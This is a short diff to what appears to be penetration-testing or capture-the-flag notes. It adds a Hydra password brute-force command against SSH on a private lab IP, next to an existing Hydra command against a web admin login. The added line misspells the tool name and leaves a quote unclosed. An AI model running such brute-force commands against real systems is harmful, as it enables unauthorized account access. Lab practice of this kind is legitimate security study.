@@ -15,3 +15,4 @@
 * Targeting portal login 
    * `sudo hydra -l frodo -P frodo_mangled.txt http-post://10.0.5.21/admin -t 4`
 * Targeting ssh 
+   * 'sudo hyrdra -l frodo.baggins -P frodo_mangled.txt 10.0.5.21 -t 8 ssh
